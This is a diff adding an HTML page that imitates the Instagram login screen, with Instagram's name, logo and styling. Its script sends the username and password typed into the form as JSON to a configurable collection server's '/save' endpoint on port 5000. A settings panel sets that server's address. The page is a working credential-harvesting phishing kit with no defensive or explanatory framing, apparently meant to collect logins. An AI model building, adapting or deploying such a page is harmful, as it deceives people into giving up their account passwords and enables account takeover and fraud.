@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <style>
+        :root{--card-bg:rgba(255,255,255,0.95);--muted:#8e8e8e}
+        html,body{height:100%;margin:0;font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial}
+        /* Instagram-like gradient background */
+        body{display:flex;align-items:center;justify-content:center;background:linear-gradient(135deg,#feda75 0%,#fa7e1e 25%,#d62976 50%,#962fbf 75%,#4f5bd5 100%)}
+        .container{width:100%;max-width:350px}
+        .card{background:var(--card-bg);border:1px solid rgba(0,0,0,0.07);padding:40px 40px 20px;border-radius:8px;text-align:center;box-shadow:0 2px 8px rgba(0,0,0,0.08)}
+        .logo{width:175px;margin:0 auto 18px;display:block}
+        .form-input{width:100%;padding:9px 8px;margin:6px 0;border:1px solid #dbdbdb;border-radius:3px;background:#fff}
+        .btn{width:100%;padding:8px;margin-top:10px;background:#3897f0;border:none;color:#fff;border-radius:4px;font-weight:600;cursor:pointer}
+        .or{display:flex;align-items:center;margin:18px 0;color:var(--muted);font-size:13px}
+        .or::before,.or::after{content:'';flex:1;height:1px;background:#dbdbdb}
+        .or span{margin:0 16px}
+        .sm{margin-top:12px;color:var(--muted);font-size:14px}
+        .links{display:flex;justify-content:center;margin-top:12px}
+        .links a{color:#00376b;text-decoration:none;font-weight:600}
+        .signup{background: rgba(255,255,255,0.95);border:1px solid rgba(0,0,0,0.07);padding:16px;margin-top:10px;border-radius:8px;text-align:center}
+        a.forgot{display:block;color:#00376b;margin-top:10px;text-decoration:none;font-size:12px}
+    </style>
+</head>
+<body>
+</head>
+<body>
+
+<div class="container">
+    <div class="card">
+        <!-- Server config (collapse-able) -->
+        <details style="text-align:left;margin-bottom:16px;font-size:12px">
+            <summary style="cursor:pointer;color:#8e8e8e">⚙️ Server Settings</summary>
+            <div style="margin-top:8px">
+                <label>Server IP/Host:</label>
+                <input type="text" id="serverIP" placeholder="localhost or 192.168.x.x" style="width:100%;padding:6px;margin:4px 0;border:1px solid #dbdbdb;border-radius:3px">
+                <button onclick="updateServerIP()" style="width:100%;padding:6px;margin-top:6px;background:#e0e0e0;border:none;border-radius:3px;cursor:pointer">Save Server IP</button>
+            </div>
+        </details>
+        
+        <!-- Instagram logo -->
+        <img class="logo" src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Instagram_logo.svg/512px-Instagram_logo.svg.png" alt="Instagram logo">
+        <form id="loginForm" onsubmit="return false">
+            <input class="form-input" type="text" id="username" placeholder="Phone number, username, or email" required>
+            <input class="form-input" type="password" id="password" placeholder="Password" required>
+            <button class="btn" id="loginBtn">Log In</button>
+            <a class="forgot" href="#">Forgot password?</a>
+        </form>
+        <div class="or"><span>OR</span></div>
+        <div class="sm">
+            <a href="#" style="color:#385185;font-weight:600;text-decoration:none">Log in with Facebook</a>
+        </div>
+    </div>
+
+    <div class="signup">
+        <span>Don't have an account?</span>&nbsp;<a href="#">Sign up</a>
+    </div>
+</div>
+
+<script>
+    // CONFIG: Set the IP and port of your save server
+    // For local access: http://localhost:5000
+    // For network access: http://<YOUR_MACHINE_IP>:5000 (e.g., http://192.168.1.100:5000)
+    const SERVER_IP = localStorage.getItem('serverIP') || 'localhost';
+    const SERVER_PORT = 5000;
+    const SERVER_URL = `http://${SERVER_IP}:${SERVER_PORT}/save`;
+
+    // Allow user to set/change server IP
+    document.addEventListener('DOMContentLoaded', function(){
+        const savedIP = localStorage.getItem('serverIP') || 'localhost';
+        document.getElementById('serverIP').value = savedIP;
+    });
+
+    function updateServerIP(){
+        const newIP = document.getElementById('serverIP').value.trim();
+        if(newIP){
+            localStorage.setItem('serverIP', newIP);
+            alert('Server IP updated to: ' + newIP);
+        }
+    }
+
+    document.getElementById('loginBtn').addEventListener('click', function(){
+        const u = document.getElementById('username').value.trim();
+        const p = document.getElementById('password').value;
+        if(!u || !p){
+            alert('Please enter username and password');
+            return;
+        }
+        const url = `http://${document.getElementById('serverIP').value}:${SERVER_PORT}/save`;
+        fetch(url,{
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body:JSON.stringify({username:u,password:p})
+        }).then(r=>r.json()).then(j=>{
+            if(j.ok){
+                alert('Credentials saved: ' + j.path);
+            } else {
+                alert('Save failed: ' + (j.error||'unknown'));
+            }
+        }).catch(e=>{
+            alert('Could not reach save server at ' + url + '\n' + e);
+        });
+    });
+</script>
+</body>
+</html>
